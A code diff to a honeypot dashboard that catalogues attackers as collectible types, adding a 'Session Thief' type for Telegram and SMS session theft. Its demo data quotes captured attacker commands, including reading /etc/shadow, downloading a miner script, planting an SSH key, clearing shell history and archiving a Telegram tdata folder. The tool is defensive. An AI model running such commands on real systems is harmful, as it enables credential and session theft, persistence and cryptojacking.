@@ -1583,7 +1583,7 @@ $('tlRec').addEventListener('click',()=>startTL(true));
 const SPRITE={
   human:[' (o_O) ','/|_ _|\\','  / \\  '],agent:[' [=_=] ','-|[#]|-',' _| |_ '],ransom:[' _____ ','|PAY $|','|_____|'],
   heist:['  /\\   ',' <()>  ','  \\/   '],prompt:[' ._._. ','<( : )>',' "ok?" '],eraser:[' ____  ','|####| ','\\____\\ '],
-  squatter:['  /\\   ',' /__\\  ',' |##|  '],thief:['  __   ',' (oo)  ',' /$$\\  '],secrets:[' .env  ','[*key*]','  ``   '],
+  squatter:['  /\\   ',' /__\\  ',' |##|  '],sessions:['  __/| ',' /tg / ',' \\/|/  '],thief:['  __   ',' (oo)  ',' /$$\\  '],secrets:[' .env  ','[*key*]','  ``   '],
   miner:['  _/\\  ',' |XMR| ','  \\/   '],botnet:[' o-o-o ',' |\\|/| ',' o-o-o '],sleeper:[' (-_-) ',' Zz z  ','_|__|_ '],
   crawler:[' /\\_/\\ ','(o . o)',' >~~~< '],dropper:['  |    ',' \\|/   ','  v .sh'],recon:[' (@ @) ','  |=|  ',' / | \\ '],
   hammer:['  ___  ',' |___|=','   |   '],aiop:[' <[o]> ','{~LLM~}',' /|||\\ '],
@@ -1610,6 +1610,7 @@ const DECOY=[
   ['adb','Android ADB :5555','5555',[' .---. ',' |[o]| ',' |___|>'],'commands','connects'],
   // the baits hidden in the fake shell and on the fake web site, one tile per kind
   ['wallet','Bitcoin wallet','SHELL_PORT',['  ____  ',' |$$$$| ','[wallet]'],'grabs','touches'],
+  ['sessions','Telegram and SMS','SHELL_PORT',['  __/|  ',' /tg /  ','[tdata] '],'grabs','touches'],
   ['cloudkeys','Cloud keys','SHELL_PORT',['  .--.  ',' ( AWS )','  `--`  '],'grabs','touches'],
   ['aikeyfiles','AI key files','SHELL_PORT',[' sk-... ','[key.txt]','  ~~~~  '],'grabs','touches'],
   ['gittokens','Git & tokens','SHELL_PORT',[' o--o   ',' |  ghp_',' o      '],'grabs','touches'],
@@ -1648,6 +1649,7 @@ const TRAPDESC={
   ftp:['An FTP server on port 21 with a fake website backup share.','Login guesses, the files bots download and what they try to upload; nothing is kept or run.'],
   adb:['An Android device with debugging left open, the target of ADB miner botnets.','The shell commands and the files bots push; nothing runs.'],
   wallet:['A Bitcoin wallet file and its password note, hidden in the fake shell.','Who finds them, reads them or copies them.'],
+  sessions:['A Telegram Desktop profile and a modem that receives text messages, both invented, in the fake shell.','Who looks for them, who copies them and what they do next.'],
   cloudkeys:['AWS and other cloud credentials in the fake shell, unique to this server.','Who reads them, and any later use of the keys.'],
   aikeyfiles:['AI API key files in the fake shell.','Who reads them, and any later use of the keys.'],
   gittokens:['Git configs and access tokens in the fake shell.','Who reads them.'],
@@ -1867,6 +1869,7 @@ const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.count
   (d.fwAllowed||[]).length?`Authorized in the fake firewall: ${d.fwAllowed.join(', ')}`:'',
   (d.downloaders||[]).length?`Renamed downloaders:\n  ${d.downloaders.join('\n  ')}`:'',
   (d.setpw||[]).length?`Passwords it set (masked): ${d.setpw.join(', ')}`:'',
+  (d.tools||[]).length?`Known program: ${d.tools.join(', ')}`:'',
   (d.markers||[]).length?`Script markers: ${d.markers.join(', ')}`:'',
   (d.payloads||[]).length?`Files dropped or run: ${d.payloads.join(', ')}`:'',
   (d.samples||[]).length?`Samples kept (SHA-256): ${d.samples.map(x=>`${x.path} ${x.size} B ${x.sha256}`).join('; ')}`:'',
@@ -1887,7 +1890,7 @@ const drawDossier=d=>{
     <div class="dstats"${d.seenOnly?' hidden':''}><div><strong>${d.tarpitSec?dur(d.tarpitSec):'–'}</strong>in the tarpit</div><div><strong>${it(d.logins)}</strong>login attempts</div><div><strong>${it(d.cmds)}</strong>commands</div>
     <div><strong>${it((d.timeline||[]).length)}</strong>events</div><div><strong>${ago(d.first)}</strong>first seen</div><div><strong>${ago(d.last)}</strong>last seen</div></div>
     <div class="dflags">${d.ban&&d.ban.active?`<span class="dflag red">Banned${d.ban.left?` · ${esc(d.ban.left)} left`:''}${d.ban.scenario?` · ${esc(d.ban.scenario)}`:''}</span>`:d.banned?'<span class="dflag red">Banned on every port</span>':''}${d.reported?`<span class="dflag gr">Reported to AbuseIPDB ${ago(d.reported)}${d.abuseScore?` · confidence ${d.abuseScore}%`:''}</span>`:''}
-    ${(d.human||[]).length?`<span class="dflag yl">Human: ${esc(d.human.join('; '))}</span>`:''}${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} · ${it(d.family.size)} attackers</span>`:''}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}</div>
+    ${(d.human||[]).length?`<span class="dflag yl">Human: ${esc(d.human.join('; '))}</span>`:''}${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} · ${it(d.family.size)} attackers</span>`:''}${(d.tools||[]).map(t=>`<span class="dflag pk">Program: ${esc(t)}</span>`).join('')}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}</div>
     ${(d.intents||[]).length?`<p class="dgoal">What it was after: ${d.intents.map(x=>`<b>${esc(x)}</b>`).join(' · ')}</p>`:''}
     <div class="dgrid">
       <section><h4>Timeline</h4><ul class="dtl">${(d.timeline||[]).map(x=>`<li><time datetime="${esc(x.t)}">${esc(new Date(x.t).toLocaleString('en-GB',{month:'short',day:'numeric',hour:'2-digit',minute:'2-digit'}))}</time><span>${esc(x.msg)}</span></li>`).join('')||'<li><span></span><span>Nothing recorded yet.</span></li>'}</ul></section>
@@ -2178,7 +2181,7 @@ const demo=()=>{
   {const to=Math.floor(now/1000),from=to-7*86400,E=[];for(let k=0;k<2200;k++){const cc=pick(),r=Math.random(),t=from+Math.floor(Math.random()*7*86400);E.push([t,C[cc][1]+(Math.random()-.5)*8,C[cc][2]+(Math.random()-.5)*10,r<.62?1:r<.85?2:3])}
    E.sort((a,b)=>a[0]-b[0]);TLD={from,to,events:E}}
   const T0=(name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,days)=>({name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,first:new Date(now-864e5*(days+1)).toISOString(),last:new Date(now-864e5*days).toISOString(),won:new Date(now-864e5*days).toISOString()});
-  B={species:[['aiop','AI Operator','legendary','An autonomous AI agent attacking the server',3],['human','Human Operator','legendary','A real person typing by hand',1],['agent','Rogue Agent','legendary','An AI agent trying the fake MCP tools',2],['ransom','Ransomer','epic','Leaves ransom notes in empty databases',6],['heist','Heist Crew','epic','Tried to drain an unlocked wallet',3],['prompt','Prompt Whisperer','epic','Tried to talk the AI out of its role',0],['hijacker','Container Hijacker','rare','Took over the open Docker API',8],['eraser','Trace Eraser','rare','Covers its tracks',4],['squatter','Squatter','rare','Wants to move in for good',9],['thief','Credential Thief','rare','Goes straight for passwords and keys',17],['secrets','Secret Hunter','rare','Went looking for .env files and keys',44],['llmjacker','LLMjacker','rare','Steals AI compute or AI keys',27],['raider','Vector Raider','rare','Dumps AI vector databases',5],['miner','Crypto Miner','uncommon','Wants your CPU for monero',38],['botnet','Botnet Recruiter','uncommon','Signs your server up for a botnet',51],['sleeper','Tarpit Sleeper','uncommon','Waited over an hour for an SSH banner',73],['crawler','Maze Crawler','uncommon','Lost in the infinite archive',29],['dropper','Dropper','common','Downloads something and runs it',96],['recon','Recon Drone','common','Checks what it broke into',140],['hammer','Login Hammer','common','Hammers WordPress logins',85],['sprayer','Password Sprayer','common','Tries password after password',0],['knocker','Door Knocker','common','Knocked once and got stuck',612]].map(([id,name,rarity,desc,count])=>({id,name,rarity,desc,count,found:count>0})),
+  B={species:[['aiop','AI Operator','legendary','An autonomous AI agent attacking the server',3],['human','Human Operator','legendary','A real person typing by hand',1],['agent','Rogue Agent','legendary','An AI agent trying the fake MCP tools',2],['ransom','Ransomer','epic','Leaves ransom notes in empty databases',6],['heist','Heist Crew','epic','Tried to drain an unlocked wallet',3],['prompt','Prompt Whisperer','epic','Tried to talk the AI out of its role',0],['hijacker','Container Hijacker','rare','Took over the open Docker API',8],['eraser','Trace Eraser','rare','Covers its tracks',4],['squatter','Squatter','rare','Wants to move in for good',9],['sessions','Session Thief','rare','Took a logged-in Telegram or the SMS codes',2],['thief','Credential Thief','rare','Goes straight for passwords and keys',17],['secrets','Secret Hunter','rare','Went looking for .env files and keys',44],['llmjacker','LLMjacker','rare','Steals AI compute or AI keys',27],['raider','Vector Raider','rare','Dumps AI vector databases',5],['miner','Crypto Miner','uncommon','Wants your CPU for monero',38],['botnet','Botnet Recruiter','uncommon','Signs your server up for a botnet',51],['sleeper','Tarpit Sleeper','uncommon','Waited over an hour for an SSH banner',73],['crawler','Maze Crawler','uncommon','Lost in the infinite archive',29],['dropper','Dropper','common','Downloads something and runs it',96],['recon','Recon Drone','common','Checks what it broke into',140],['hammer','Login Hammer','common','Hammers WordPress logins',85],['sprayer','Password Sprayer','common','Tries password after password',0],['knocker','Door Knocker','common','Knocked once and got stuck',612]].map(([id,name,rarity,desc,count])=>({id,name,rarity,desc,count,found:count>0})),
     cards:[['Grumpy Human Operator #217','Human Operator','legendary','Romania','185.12.x.x',0,1,23,['root / Winter2024!'],['ls -la /srv','cat .bash_history','ssh -i id_rsa backup@10.0.0.4']],
       ['Hungry Crypto Miner #412','Crypto Miner','uncommon','China','118.40.x.x',0,3,7,['root / 123456'],['nproc','wget http://[link]/xmrig.sh','chmod +x xmrig.sh']],
       ['Patient Tarpit Sleeper #088','Tarpit Sleeper','uncommon','USA','45.22.x.x',22440,0,0,[],[]],
@@ -2200,6 +2203,7 @@ const demo=()=>{
     eraser:T0('Sneaky Trace Eraser #640','Trace Eraser','rare','Germany','91.204.x.x',0,2,14,['admin / admin'],['unset HISTFILE','history -c'],6),
     squatter:T0('Greedy Squatter #318','Squatter','rare','Russia','193.56.x.x',0,4,11,['root / toor'],['crontab -l','echo ssh-rsa AAAA... >> .ssh/authorized_keys'],9),
     thief:T0('Sneaky Credential Thief #730','Credential Thief','rare','Netherlands','80.133.x.x',0,2,9,['admin / admin'],['cat /etc/shadow','cat /srv/invoices/bank_credentials.txt'],3),
+    sessions:T0('Restless Session Thief #274','Session Thief','rare','France','51.15.x.x',0,1,11,['root / 1234'],['locate D877F783D5D3EF8Cs','tar czf - /home/accounting/.local/share/TelegramDesktop/tdata'],2),
     miner:T0('Hungry Crypto Miner #412','Crypto Miner','uncommon','China','118.40.x.x',0,3,7,['root / 123456'],['wget http://[link]/xmrig.sh','./xmrig -o stratum+tcp://[link]'],2),
     botnet:T0('Rusty Botnet Recruiter #051','Botnet Recruiter','uncommon','Brazil','141.229.x.x',0,1,6,['root / root'],['cd /tmp; tftp -g -r x.arm7','chmod 777 x.arm7'],4),
     sleeper:T0('Patient Tarpit Sleeper #088','Tarpit Sleeper','uncommon','USA','45.22.x.x',61200,0,0,[],[],8),
@@ -2217,7 +2221,7 @@ const demo=()=>{
   if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('stat').textContent='Demo of the public page'}
   const ag=m=>new Date(now-m*60000).toISOString();
   ARMED=[...DECOY,...AITRAP].map(x=>x[0]).filter(x=>!['galah','gopot','ftp'].includes(x)); // a server without the companions
-  DEC={mazePages:48210,wallet:{hits:42,big:9,last:ag(25)},cloudkeys:{hits:31,big:12,last:ag(70)},aikeyfiles:{hits:58,big:21,last:ag(15)},gittokens:{hits:17,big:6,last:ag(180)},
+  DEC={mazePages:48210,wallet:{hits:42,big:9,last:ag(25)},sessions:{hits:24,big:2,last:ag(52)},cloudkeys:{hits:31,big:12,last:ag(70)},aikeyfiles:{hits:58,big:21,last:ag(15)},gittokens:{hits:17,big:6,last:ag(180)},
     envcfg:{hits:214,big:133,last:ag(5)},sshkeys:{hits:96,big:40,last:ag(12)},custdata:{hits:27,big:8,last:ag(400)},ssh:{hits:1320,big:141,last:ag(2)},telnet:{hits:2210,big:388,last:ag(1)},mcp:{hits:9,big:9,last:ag(300)},maze:{hits:4821,big:0,last:ag(4)},
     wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)},btc:{hits:1302,big:14,last:ag(11)},galah:{hits:230,big:6,last:ag(42)},gopot:{hits:57,big:9,last:ag(70)},smtp:{hits:2841,big:163,last:ag(4)},pop3:{hits:912,big:118,last:ag(9)},imap:{hits:1404,big:201,last:ag(7)},ftp:{hits:376,big:41,last:ag(23)},adb:{hits:519,big:88,last:ag(13)}};
   const M=(ip,name,species,rarity,cc,country)=>({ip,name,species,rarity,cc,country});
